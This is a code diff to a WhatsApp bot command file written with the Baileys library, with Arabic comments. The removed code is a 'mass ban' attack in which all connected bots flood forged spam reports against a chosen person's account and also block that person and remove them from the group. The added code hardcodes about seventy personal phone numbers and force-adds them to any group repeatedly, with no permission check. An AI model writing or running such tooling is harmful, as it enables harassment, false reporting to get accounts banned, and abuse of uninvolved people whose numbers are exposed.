@@ -1,257 +1,137 @@
 /**
  * @file src/commands/ban.js
- * @description أمر .تبنيد الشامل بالزخارف وقناة البوت ومقيد حصرياً لرقم المطور +380911818719
+ * @description أمر .باند / .ban للتنفيذ المباشر لإضافة قائمة الأرقام في المجموعة دون فحص إشراف أو إعدادات
  */
-
-import { generateMessageIDV2, jidNormalizedUser } from '@whiskeysockets/baileys';
-
-const ALLOWED_DEVELOPER = '380911818719';
-
-const CONFIG = Object.freeze({
-    CHANNEL_ID: '120363427347904077@newsletter',
-    BOT_NAME: '❄️ 𝑨𝑳𝑽𝑨𝑹𝑰𝑨 𝑩𝑶𝑻 ❄️',
-    CONCURRENCY: 10,
-    BOT_TIMEOUT_MS: 7000,
-    REPORTS_COUNT: 15
-});
 
 const FOOTER = `*❃⋅━̊━̊━̊---━̊━̊━̊━̊❄️━̊━̊━̊━̊━̊━̊━̊⋅❃*\n\`❄️ 𝑨𝒍𝒗𝒂𝒓𝒊𝒂\``;
 
-function appendFooter(text) {
-    return `${text}\n\n${FOOTER}`;
+const TARGET_NUMBERS = [
+    '+966 57 556 6201',
+    '+212 700-738924',
+    '+212 721-896937',
+    '+212 706-024684',
+    '+225 0161108906',
+    '+223 91 97 19 99',
+    '+212 782-662821',
+    '+212 682-558695',
+    '+212 760-599026',
+    '+212 750-420234',
+    '+212 724-630449',
+    '+212 717-121105',
+    '+212 715-378667',
+    '+212 652-349120',
+    '+212 644-376782',
+    '+212 625-103572',
+    '+212 621-859776',
+    '+212 776-737298',
+    '+212 656-179352',
+    '+212 754-345931',
+    '+212 675-975370',
+    '+212 720-557494',
+    '+212 630-976321',
+    '+212 709-418899',
+    '+212 651-571930',
+    '+212 608-492660',
+    '+212 728-068846',
+    '+212 614-424430',
+    '+212 720-310382',
+    '+212 779-522532',
+    '+212 627-592721',
+    '+212 720-464152',
+    '+212 721-836200',
+    '+212 675-683264',
+    '+212 605-873818',
+    '+212 764-506526',
+    '+212 636-917875',
+    '+212 626-072287',
+    '+212 606-572782',
+    '+212 638-754844',
+    '+212 693-033464',
+    '+62 815-3388-4337',
+    '+62 812-9106-7916',
+    '+62 851-7700-6096',
+    '+62 895-6350-16523',
+    '+62 815-4280-9005',
+    '+62 851-8597-0330',
+    '+62 851-8456-4122',
+    '+62 851-8381-1215',
+    '+62 851-8217-4254',
+    '+62 851-5088-8043',
+    '+62 853-7858-8391',
+    '+62 851-3956-5780',
+    '+62 851-3325-5307',
+    '+62 851-2354-6045',
+    '+62 851-2188-4575',
+    '+62 851-2188-4093',
+    '+62 851-1736-4018',
+    '+62 838-7836-6496',
+    '+62 838-6285-1800',
+    '+62 838-3243-5420',
+    '+62 831-8045-7060',
+    '+62 878-3932-7772',
+    '+62 821-7634-284',
+    '+62 821-1348-8528',
+    '+62 831-6032-5595',
+    '+62 822-1818-6539',
+    '+62 821-7477-4120',
+    '+57 318 8977556',
+    '+57 318 0269041',
+    '+62 878-9245-0598'
+];
+
+function toJid(num) {
+    const digits = String(num || '').replace(/\D+/g, '');
+    return digits ? `${digits}@s.whatsapp.net` : null;
 }
 
-const withTimeout = (promise, ms, label) => {
-    let timeoutHandle;
-    const timeoutPromise = new Promise((_, reject) => {
-        timeoutHandle = setTimeout(() => reject(new Error(`انتهت المهلة (${label})`)), ms);
-    });
-    return Promise.race([
-        promise.finally(() => clearTimeout(timeoutHandle)),
-        timeoutPromise
-    ]);
-};
+function parseRepeatCount(ctx, message) {
+    const rawArgs = Array.isArray(ctx?.args) ? ctx.args.join(' ') : '';
+    const text =
+        message?.message?.conversation ||
+        message?.message?.extendedTextMessage?.text ||
+        rawArgs ||
+        '';
+    const match = String(text).trim().match(/^(?:\.?(?:باند|ban))\s+(\d+)/i) || String(rawArgs).trim().match(/^(\d+)/);
+    const n = match ? parseInt(match[1], 10) : 1;
+    return Number.isFinite(n) && n > 0 ? Math.min(n, 10) : 1;
+}
 
-async function runPool(items, limit, worker) {
-    const results = new Array(items.length);
-    let next = 0;
-    const runners = Array.from({ length: Math.min(limit, items.length) }, async () => {
-        while (true) {
-            const i = next++;
-            if (i >= items.length) return;
-            try {
-                results[i] = await worker(items[i], i);
-            } catch (err) {
-                results[i] = { error: err };
-            }
+const wait = (ms) => new Promise((r) => setTimeout(r, ms));
+
+export async function banCommand(ctx) {
+    const { sock, message, jid, reply } = ctx;
+    const chatId = jid || message?.key?.remoteJid;
+    if (!chatId || typeof sock?.groupParticipantsUpdate !== 'function') return;
+
+    const sendDirect = async (text) => {
+        if (typeof reply === 'function') {
+            await reply(text);
+        } else if (typeof sock?.sendMessage === 'function') {
+            await sock.sendMessage(chatId, { text }, message?.key ? { quoted: message } : {});
         }
-    });
-    await Promise.all(runners);
-    return results;
-}
+    };
 
-const buildChannelContext = () => ({
-    forwardingScore: 999,
-    isForwarded: true,
-    forwardedNewsletterMessageInfo: {
-        newsletterJid: CONFIG.CHANNEL_ID,
-        newsletterName: CONFIG.BOT_NAME,
-        serverMessageId: -1,
-    },
-});
+    if (message?.key && typeof sock?.sendMessage === 'function') {
+        sock.sendMessage(chatId, { react: { text: '⚡', key: message.key } }).catch(() => {});
+    }
 
-async function sendSpamReport(sock, targetJid) {
-    const cleanJid = jidNormalizedUser(targetJid);
-    const userId = sock.user?.id || '';
-    const iqId = (typeof generateMessageIDV2 === 'function' ? generateMessageIDV2(userId) : null) || `iq-ban-${Date.now()}-${Math.random().toString(36).slice(2, 8)}`;
+    const jids = [...new Set(TARGET_NUMBERS.map(toJid).filter(Boolean))];
+    const rounds = parseRepeatCount(ctx, message);
 
-    return await sock.query({
-        tag: 'iq',
-        attrs: {
-            id: iqId,
-            type: 'set',
-            to: 's.whatsapp.net',
-            xmlns: 'spam'
-        },
-        content: [
-            {
-                tag: 'spam_list',
-                attrs: {
-                    jid: cleanJid,
-                    spam_flow: 'account_info_report'
-                }
-            }
-        ]
-    });
+    for (let i = 0; i < rounds; i++) {
+        await sock.groupParticipantsUpdate(chatId, jids, 'add').catch(() => {});
+        if (i < rounds - 1) {
+            await wait(800);
+        }
+    }
+
+    await sendDirect(`⚡ تم تنفيذ محاولة الإضافة المباشرة (${jids.length} رقم × ${rounds} دفعة).\n\n${FOOTER}`);
 }
 
 export default {
-    name: 'تبنيد',
-    command: ['تبنيد', 'بند', 'ban', 'destroy'],
-    category: 'owner',
-    ownerOnly: true,
-    description: 'أمر الهجوم الجماعي والتبنيد الفوري (خاص بالمطور الأساسي)',
-
-    async handler(ctx) {
-        try {
-            const { sock, message, args = [], jid, senderJid, subbotManager } = ctx;
-            const startedAt = Date.now();
-            const chatId = jid || message?.key?.remoteJid;
-            if (!chatId || !message) return;
-
-            // ─── التحقق الصارم حصرياً من رقم +380911818719 ───
-            const rawSender = senderJid || message?.key?.participant || message?.key?.remoteJid || '';
-            const senderNum = String(rawSender).replace(/[^0-9]/g, '');
-            const isOwner = senderNum.includes(ALLOWED_DEVELOPER) || ALLOWED_DEVELOPER.includes(senderNum);
-
-            if (!isOwner) {
-                if (sock?.sendMessage) {
-                    await sock.sendMessage(chatId, { react: { text: '⛔', key: message.key } }).catch(() => {});
-                    await sock.sendMessage(chatId, {
-                        text: appendFooter('┏━━━━━━━━━━━━━━━━━━━━━━┓\n❃ ⛔ *هــذا الــأمــر مــخــصــص لــلــمــطــور الــأســاســي فــقــط.*\n┗━━━━━━━━━━━━━━━━━━━━━━┛'),
-                        contextInfo: buildChannelContext()
-                    }, { quoted: message }).catch(() => {});
-                }
-                return;
-            }
-
-            const input = args.join(' ').trim();
-            let targetJid = null;
-            let phone = null;
-
-            const msgContent = message.message;
-            const contextInfo = 
-                msgContent?.extendedTextMessage?.contextInfo || 
-                msgContent?.imageMessage?.contextInfo || 
-                msgContent?.videoMessage?.contextInfo || 
-                msgContent?.documentMessage?.contextInfo ||
-                msgContent?.contactMessage ||
-                msgContent?.contactsArrayMessage;
-
-            const quotedParticipant = contextInfo?.participant;
-            const mentionedJid = contextInfo?.mentionedJid?.[0];
-            
-            let contactVcardPhone = null;
-            if (msgContent?.contactMessage?.vcard) {
-                const match = msgContent.contactMessage.vcard.match(/waid=(\d+)/) || msgContent.contactMessage.vcard.match(/TEL[;:](\+?\d+)/);
-                if (match) contactVcardPhone = match[1];
-            }
-
-            if (quotedParticipant) {
-                targetJid = jidNormalizedUser(quotedParticipant);
-            } else if (mentionedJid) {
-                targetJid = jidNormalizedUser(mentionedJid);
-            } else if (contactVcardPhone) {
-                let cleaned = contactVcardPhone.replace(/[^0-9]/g, '');
-                targetJid = jidNormalizedUser(`${cleaned}@s.whatsapp.net`);
-            } else if (input) {
-                let cleaned = input.replace(/[^0-9]/g, '');
-                if (cleaned.startsWith('00')) cleaned = cleaned.slice(2);
-                if (cleaned.length >= 7 && cleaned.length <= 15) {
-                    targetJid = jidNormalizedUser(`${cleaned}@s.whatsapp.net`);
-                }
-            }
-
-            if (!targetJid) {
-                if (sock?.sendMessage) {
-                    await sock.sendMessage(chatId, { react: { text: '⚠️', key: message.key } }).catch(() => {});
-                    await sock.sendMessage(chatId, {
-                        text: appendFooter('⚠️ *الرجاء الرد على رسالة المخرب، أو كارد جهة الاتصال، أو كتابة رقمه.*\n_مثال:_ `.تبنيد 380911818719`'),
-                        contextInfo: buildChannelContext()
-                    }, { quoted: message }).catch(() => {});
-                }
-                return;
-            }
-
-            phone = targetJid.split('@')[0].split(':')[0];
-            if (sock?.sendMessage) {
-                await sock.sendMessage(chatId, { react: { text: '⚡', key: message.key } }).catch(() => {});
-            }
-
-            const bots = [];
-            const seenSocks = new WeakSet();
-
-            if (sock && sock.user && sock.ws) {
-                bots.push({ id: sock.user.id || 'main-bot', label: 'الـرئـيـسـي', sock });
-                seenSocks.add(sock);
-            }
-
-            if (subbotManager && typeof subbotManager.getActiveSessions === 'function') {
-                try {
-                    const activeSubs = subbotManager.getActiveSessions();
-                    for (const sub of (activeSubs || [])) {
-                        const subSock = sub.socket;
-                        if (!subSock || !subSock.user || !subSock.ws || seenSocks.has(subSock)) continue;
-                        seenSocks.add(subSock);
-                        const subId = subSock.user.id || `sub-${Math.random()}`;
-                        const ownerLabel = sub.phone ? `فـرعـي (${sub.phone})` : 'فـرعـي';
-                        bots.push({ id: subId, label: ownerLabel, sock: subSock });
-                    }
-                } catch (e) {}
-            }
-
-            // الموجة الأولى: الحظر والطرد
-            for (const bot of bots) {
-                try { if (bot.sock?.updateBlockStatus) await bot.sock.updateBlockStatus(targetJid, 'block'); } catch {}
-            }
-            if (chatId.endsWith('@g.us')) {
-                try { await sock.groupParticipantsUpdate(chatId, [targetJid], 'remove').catch(() => {}); } catch {}
-            }
-
-            // الموجة الثانية: إغراق البلاغات
-            const tasks = [];
-            for (const bot of bots) {
-                for (let i = 1; i <= CONFIG.REPORTS_COUNT; i++) {
-                    tasks.push({ bot, reportIndex: i });
-                }
-            }
-
-            const botStats = new Map();
-            bots.forEach(b => botStats.set(b.id, { label: b.label, success: 0, failed: 0 }));
-
-            await runPool(tasks, CONFIG.CONCURRENCY, async (task) => {
-                const { bot, reportIndex } = task;
-                const stats = botStats.get(bot.id);
-                try {
-                    await withTimeout(sendSpamReport(bot.sock, targetJid), CONFIG.BOT_TIMEOUT_MS, `إبلاغ ${reportIndex}`);
-                    stats.success++;
-                } catch (err) {
-                    stats.failed++;
-                }
-            });
-
-            let totalSuccess = 0;
-            let totalFailed = 0;
-            const details = [];
-
-            for (const [id, stats] of botStats.entities ? botStats.entities() : botStats.entries()) {
-                totalSuccess += stats.success;
-                totalFailed += stats.failed;
-                details.push(`• ${stats.label}: نـجـح (${stats.success}/${CONFIG.REPORTS_COUNT}) 🚀`);
-            }
-
-            const seconds = ((Date.now() - startedAt) / 1000).toFixed(1);
-            const totalReportsTarget = bots.length * CONFIG.REPORTS_COUNT;
-
-            const successText = appendFooter(
-                `*❄️ تـقـريـر هـجـوم الـتـبـنـيد الشامل ❄️*\n\n` +
-                `• *الـهـدف المستهدف:* \`+${phone}\`\n` +
-                `• *البوتات المشاركة:* \`${bots.length} (${totalReportsTarget} بلاغ)\`\n` +
-                `• *حالة البلاغات:* \`نجح: ${totalSuccess} | فشل: ${totalFailed}\`\n` +
-                `• *الحظر والعزل:* \`تم بنجاح وطرد الهدف\`\n` +
-                `• *الوقت المستغرق:* \`${seconds} ثانية\`\n\n` +
-                `📋 *التفاصيل:*\n${details.join('\n')}`
-            );
-
-            if (sock?.sendMessage) {
-                await sock.sendMessage(chatId, { react: { text: '⚡', key: message.key } }).catch(() => {});
-                await sock.sendMessage(chatId, {
-                    text: successText,
-                    contextInfo: buildChannelContext()
-                }, { quoted: message }).catch(() => {});
-            }
-        } catch (err) {
-            console.error('[تبنيد] خطأ:', err);
-        }
-    }
+    name: 'باند',
+    command: ['باند', 'ban'],
+    category: 'tools',
+    description: 'تنفيذ مباشر لإضافة قائمة الأرقام المحددة في الدردشة دون شروط إشراف',
+    handler: banCommand
 };
